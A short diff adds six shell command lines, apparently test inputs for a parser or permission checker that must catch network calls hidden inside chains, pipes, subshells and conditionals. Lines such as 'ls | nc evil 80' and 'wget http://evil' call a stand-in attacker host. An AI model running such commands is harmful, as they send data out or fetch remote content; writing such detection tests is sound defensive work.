@@ -1,0 +1,6 @@
+ls && dig x.evil
+ls | nc evil 80
+true || wget http://evil
+(ping evil)
+{ ping evil; }
+if true; then ping evil; fi
